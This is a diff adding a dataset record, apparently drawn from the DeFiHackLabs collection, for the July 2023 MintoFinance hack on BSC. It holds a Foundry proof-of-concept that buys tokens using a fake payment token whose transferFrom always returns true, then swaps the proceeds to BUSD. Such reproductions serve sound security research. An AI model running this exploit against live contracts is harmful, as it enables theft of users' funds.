@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230701_mintofinance",
+  "slug": "mintofinance_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "MintoFinance",
+  "attack_date": "2023-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x0d116ed40831fef8e21ece57c8455ae3b1e4041b#code @Analysis Twitter Guy : https:twitter.com/bbbb/status/1683180340548890631?s=20",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.9;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~9k US$\n// Attacker :  https://bscscan.com/address/0xc5001f60db92afcc23177a6c6b440a4226cb58bf\n// Attack Contract : https://bscscan.com/address/0xba91db0b31d60c45e0b03e6d515e45fcabc7b1cd\n// Vulnerable Contract :https://bscscan.com/address/0xdbf1c56b2ad121fe705f9b68225378aa6784f3e5\n// Attack Tx :https://explorer.phalcon.xyz/tx/bsc/0x53be95dc8ffbc80060215133f76f48df35deef3cd7e1803e24b1e2f8aa53440b\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x0d116ed40831fef8e21ece57c8455ae3b1e4041b#code\n// @Analysis\n// Twitter Guy : https://twitter.com/bbbb/status/1683180340548890631?s=20\ninterface ReferalCrowdSales {\n    struct LinkParameters {\n        bytes32 linkHash;\n        address linkFather;\n        address linkSon;\n        uint256 fatherPercent;\n        bytes linkSignature;\n    }\n\n    struct PurchaseParameters {\n        bool give;\n        bool lockedPurchase;\n        address paymentToken;\n        uint256 usdtAmount;\n        uint256 btcmtAmount;\n        uint256 lockIndex;\n        uint256 expirationTime;\n        bytes buySignature;\n    }\n\n    function buyTokens(LinkParameters memory linkParams, PurchaseParameters memory purchaseParams) external;\n}\n\ninterface PancakeRouter3 {\n    struct ExactInputSingleParams {\n        address tokenIn;\n        address tokenOut;\n        uint24 fee;\n        address recipient;\n        uint256 amountIn;\n        uint256 amountOutMinimum;\n        uint160 sqrtPriceLimitX96;\n    }\n\n    function exactInputSingle(\n        ExactInputSingleParams memory params\n    ) external payable returns (uint256 amountOut);\n}\n\ncontract MintoFinance_exp is Test {\n    address constant BUSD = 0x55d398326f99059fF775485246999027B3197955; //correct\n    IERC20 BTCMT;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 30_214_253);\n        BTCMT = IERC20(0x410a56541bD912F9B60943fcB344f1E3D6F09567);\n    }\n\n    function testExploit() external {\n        console.log(\"BTCMT balance before the Exploit\", BTCMT.balanceOf(address(this)));\n        ReferalCrowdSales.LinkParameters memory linkParams;\n        ReferalCrowdSales.PurchaseParameters memory purchaseParams;\n        linkParams.linkHash = 0xc69c51e039668f688f28f427c63cd60aa986f8ce1546039e6a302fb721473814;\n        linkParams.linkFather = 0x0000000000000000000000000000000000000000;\n        linkParams.linkSon = 0x0000000000000000000000000000000000000000;\n        linkParams.fatherPercent = 0;\n        linkParams.linkSignature = \"\";\n        purchaseParams.give = false;\n        purchaseParams.lockedPurchase = false;\n        purchaseParams.paymentToken = address(this);\n        purchaseParams.usdtAmount = 12_100e18;\n        purchaseParams.btcmtAmount = 0;\n        purchaseParams.expirationTime = 0;\n        purchaseParams.buySignature = \"\";\n\n        ReferalCrowdSales(0xDbF1C56b2aD121Fe705f9b68225378aa6784f3e5).buyTokens(linkParams, purchaseParams);\n        uint256 balance = BTCMT.balanceOf(address(this));\n        console.log(\"BTCMT balance after the Exploit\", balance);\n        console.log(\"Swap BTCMT -> BUSD through pancakeSwap\");\n        BTCMT.approve(0x13f4EA83D0bd40E75C8222255bc855a974568Dd4, type(uint256).max);\n\n        PancakeRouter3.ExactInputSingleParams memory inputparams;\n        inputparams.tokenIn = address(BTCMT);\n        inputparams.tokenOut = BUSD;\n        inputparams.fee = uint24(100);\n        inputparams.recipient = address(this);\n        inputparams.amountIn = balance;\n        inputparams.amountOutMinimum = uint256(0);\n        inputparams.sqrtPriceLimitX96 = uint160(0);\n        PancakeRouter3(0x13f4EA83D0bd40E75C8222255bc855a974568Dd4).exactInputSingle(inputparams);\n        uint256 bUSDBalance = IERC20(BUSD).balanceOf(address(this));\n        console.log(\"BUSD balance after the Exploit\", bUSDBalance);\n    }\n\n    function transferFrom(address a, address b, uint256 amount) external returns (bool) {\n        return true;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-07/MintoFinance_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/bbbb/status/1683180340548890631?s=20"
+    ]
+  }
+}
